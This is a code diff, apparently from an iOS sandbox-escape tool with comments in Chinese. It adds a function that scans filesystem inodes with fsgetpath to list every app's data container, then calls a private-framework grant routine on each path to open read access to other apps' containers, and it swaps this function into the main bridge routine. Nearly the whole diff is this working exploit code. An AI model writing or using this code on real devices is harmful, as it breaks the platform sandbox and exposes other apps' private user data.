@@ -883,6 +883,65 @@ static void *wq_thread_body(void *ctx)
 //   之后 grant … → 6,7,8 … 279                                  全部成功
 // 即：父目录被拒，逐个 App 容器 UUID 路径授权才成功。
 // 因此走 enumerated_applications 拿列表，再逐个 grant_path。
+
+// fsgetpath 扫 inode → 枚举所有 App 容器路径（不依赖 worse_query_run）
+// 然后逐个 worse_query_grant_path，句柄递增即该容器可读。
+#include <sys/mount.h>
+static int sbx_pathleak(void)
+{
+    NSString *fw = [[[NSBundle mainBundle] privateFrameworksPath]
+                    stringByAppendingPathComponent:@"libuiopsersvc.framework/libuiopsersvc"];
+    void *h = dlopen(fw.fileSystemRepresentation, RTLD_LAZY);
+    int64_t (*grant)(NSString *) = h ? (int64_t (*)(NSString *))dlsym(h, "worse_query_grant_path") : NULL;
+    sbx_log(@"leak: grant=%p", (void *)grant);
+    if (!grant) return -1;
+
+    // 根卷 dev_t
+    struct statfs sfs;
+    dev_t dev = 0;
+    if (statfs("/", &sfs) == 0) dev = sfs.f_fsid.val[0];
+    sbx_log(@"leak: dev=%d scanning inodes", (int)dev);
+
+    NSMutableSet *found = [NSMutableSet set];
+    char buf[MAXPATHLEN];
+    uint64_t maxIno = 0x800000;          // 8M，先扫 0..8M
+    for (uint64_t ino = 1; ino < maxIno; ino++) {
+        ssize_t n = fsgetpath(buf, sizeof(buf), dev, ino);
+        if (n <= 0) continue;
+        if (!strstr(buf, "/Containers/Data/Application/")) continue;
+        NSString *p = [NSString stringWithUTF8String:buf];
+        NSArray *comp = [p pathComponents];
+        NSUInteger idx = [comp indexOfObject:@"Application"];
+        if (idx == NSNotFound || idx + 2 >= comp.count) continue;
+        NSString *uuid = comp[idx + 1];
+        if (uuid.length < 30) continue;
+        // 只保留根目录本身（避免每个文件都记一条）
+        NSString *root = [@"/var/mobile/Containers/Data/Application" stringByAppendingPathComponent:uuid];
+        [found addObject:root];
+        if (found.count >= 512) break;
+    }
+    sbx_log(@"leak: found %lu app containers", (unsigned long)found.count);
+
+    int ok = 0, fail = 0, shown = 0;
+    for (NSString *p in found) {
+        int64_t hd = grant(p);
+        if (hd >= 0) {
+            ok++;
+            if (shown < 8) { sbx_log(@"leak: grant %@ -> %lld", p, (long long)hd); shown++; }
+        } else {
+            fail++;
+            if (shown < 8) { sbx_log(@"leak: FAIL %@ -> %lld", p, (long long)hd); shown++; }
+        }
+    }
+    sbx_log(@"leak: ok=%d fail=%d", ok, fail);
+
+    NSArray *dirs = [[NSFileManager defaultManager]
+                     contentsOfDirectoryAtPath:@"/var/mobile/Containers/Data/Application" error:NULL];
+    sbx_log(@"leak: listing=%lu", (unsigned long)dirs.count);
+    if (dirs.count > 0) return (int)dirs.count + 1;
+    return ok;
+}
+
 static int sbx_grant_each(void)
 {
     NSString *fw = [[[NSBundle mainBundle] privateFrameworksPath]
@@ -1539,7 +1598,7 @@ int sandbox_bridge_run(void)
         // 原生初始化需要精确的调用约定：worse_query(NSString*) 实测必崩，
         // run() 未初始化会阻塞。先停用，避免每次测试都闪退。
         // 保留 sbx_native_run 代码备查，等拿到正确签名再开。
-        int nr = sbx_grant_each();
+        int nr = sbx_pathleak();
         sbx_log(@"bridge: native returned %d", nr);
         if (nr > 0) { grants += nr; g_sbxDiag[2]=0; g_sbxDiag[4]=1; usedBase = @"native_wq"; }
     }
